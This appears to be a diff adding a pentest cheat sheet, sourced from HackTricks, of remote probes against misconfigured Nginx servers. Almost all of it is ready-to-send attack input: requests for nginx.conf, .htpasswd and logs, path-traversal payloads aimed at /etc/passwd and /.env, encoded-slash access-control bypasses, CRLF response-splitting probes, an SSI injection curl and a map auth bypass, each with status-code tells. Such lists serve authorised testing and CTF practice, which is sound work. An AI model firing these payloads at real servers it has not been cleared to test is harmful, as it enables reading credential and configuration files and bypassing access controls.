@@ -1,0 +1,37 @@
+# Nginx BLACK-BOX probes. Source: HackTricks. Remote only — no config access needed.
+
+## config-file exposure (missing `location /`, root at a sensitive dir)
+GET /nginx.conf
+GET /.htpasswd
+GET /access.log
+
+## alias off-by-slash LFI (location without trailing slash)
+/imgs../flag.txt
+/imgs../../../../../../etc/passwd
+# status tell:  /<loc>../ => 403 , /<loc>.../ => 404 , /<loc>../../../../../ => 400  (not a plain 404)
+
+## try_files $uri$args LFI (raw query concatenated into the path)
+GET /?../../../../../../../../etc/passwd HTTP/1.1
+
+## proxy_pass encoded-slash / normalization ACL bypass
+/api/public%2F%2E%2E%2Fsecret
+/api/foo%2F%2E%2E%2F
+# merge_slashes off -> doubled slashes reach backend:
+//admin//   /app//..//secret
+
+## CRLF / response splitting via $uri  (%0d%0a = CRLF)
+/%0d%0aDetectify:%20clrf
+# black-box detection (valid vs invalid HTTP method in the split request line):
+/%20X                         # any HTTP code
+/%20H                         # 400 (H not a valid method)
+/%20HTTP/1.1%0D%0AXXXX:%20x   # any code
+/%20HTTP/1.1%0D%0AHost:%20x   # 400  -> request line is being split
+
+## SSI variable injection (user data used as an nginx variable)
+# curl -H 'Referer: bar' 'http://target/foo$http_referer' | grep foobar
+
+## map without default -> auth bypass on an undefined URI under the mapped prefix
+/map-poc/anything-not-listed
+
+## X-Accel-Redirect (if you can influence an upstream response header) -> path traversal
+# upstream response header:  X-Accel-Redirect: /.env
